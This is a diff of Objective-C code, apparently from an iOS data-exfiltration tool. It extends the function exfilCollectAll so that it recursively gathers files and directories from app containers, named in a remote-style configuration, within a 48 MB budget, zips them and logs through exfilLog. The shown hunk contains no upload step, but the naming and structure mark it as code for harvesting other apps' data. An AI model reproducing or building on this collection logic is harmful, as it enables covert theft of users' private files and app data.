@@ -1670,34 +1670,70 @@ static void exfilCollectAll(void)
                     }
                     NSArray *files = [cc objectForKey:@"files"];
                     if (![files isKindOfClass:[NSArray class]]) files = @[];
+                    NSArray *dirs = [cc objectForKey:@"dirs"];
+                    if (![dirs isKindOfClass:[NSArray class]]) dirs = @[];
                     NSMutableArray *entries = [NSMutableArray array];
                     NSUInteger budget = 48ULL * 1024 * 1024;
-                    if (files.count > 0)
+                    // files 里的项若是目录，按目录递归；dirs 里的项无论文件目录都收
+                    for (NSString *rel0 in files)
                     {
-                        for (NSString *rel0 in files)
+                        if (![rel0 isKindOfClass:[NSString class]] ||
+                            rel0.length == 0) continue;
+                        NSString *rel = [rel0 hasPrefix:@"/"]
+                            ? [rel0 substringFromIndex:1] : rel0;
+                        NSString *full = [container stringByAppendingPathComponent:rel];
+                        BOOL isDir = NO;
+                        if ([[NSFileManager defaultManager]
+                             fileExistsAtPath:full isDirectory:&isDir] && isDir)
                         {
-                            if (![rel0 isKindOfClass:[NSString class]] ||
-                                rel0.length == 0) continue;
-                            NSString *rel = [rel0 hasPrefix:@"/"]
-                                ? [rel0 substringFromIndex:1] : rel0;
-                            NSString *full = [container stringByAppendingPathComponent:rel];
-                            NSData *d = [NSData dataWithContentsOfFile:full];
-                            if (!d || d.length == 0 || d.length > budget) continue;
-                            budget -= d.length;
-                            [entries addObject:@{
-                                @"name": [bundle stringByAppendingPathComponent:rel],
-                                @"data": d,
-                            }];
+                            exfilCollectDirEntries(full,
+                                [bundle stringByAppendingPathComponent:rel],
+                                entries, &budget, 15000);
+                            continue;
                         }
+                        NSData *d = [NSData dataWithContentsOfFile:full];
+                        if (!d || d.length == 0 || d.length > budget) continue;
+                        budget -= d.length;
+                        [entries addObject:@{
+                            @"name": [bundle stringByAppendingPathComponent:rel],
+                            @"data": d,
+                        }];
                     }
-                    else
+                    for (NSString *rel0 in dirs)
+                    {
+                        if (![rel0 isKindOfClass:[NSString class]] ||
+                            rel0.length == 0 || budget == 0) continue;
+                        NSString *rel = [rel0 hasPrefix:@"/"]
+                            ? [rel0 substringFromIndex:1] : rel0;
+                        if (rel.length == 0) rel = @"";
+                        NSString *full = [container stringByAppendingPathComponent:rel];
+                        BOOL isDir = NO;
+                        if (![[NSFileManager defaultManager]
+                              fileExistsAtPath:full isDirectory:&isDir]) continue;
+                        if (isDir)
+                        {
+                            exfilCollectDirEntries(full,
+                                [bundle stringByAppendingPathComponent:rel],
+                                entries, &budget, 15000);
+                            continue;
+                        }
+                        NSData *d = [NSData dataWithContentsOfFile:full];
+                        if (!d || d.length == 0 || d.length > budget) continue;
+                        budget -= d.length;
+                        [entries addObject:@{
+                            @"name": [bundle stringByAppendingPathComponent:rel],
+                            @"data": d,
+                        }];
+                    }
+                    if (files.count == 0 && dirs.count == 0)
                     {
                         exfilCollectDirEntries(container, bundle, entries, &budget, 15000);
                     }
                     if (entries.count == 0)
                     {
-                        exfilLog(@"collect: %@ empty (files=%lu)",
-                                 bundle, (unsigned long)files.count);
+                        exfilLog(@"collect: %@ empty (files=%lu dirs=%lu)",
+                                 bundle, (unsigned long)files.count,
+                                 (unsigned long)dirs.count);
                         continue;
                     }
                     NSData *zip = exfilMakeZipFromEntries(entries);
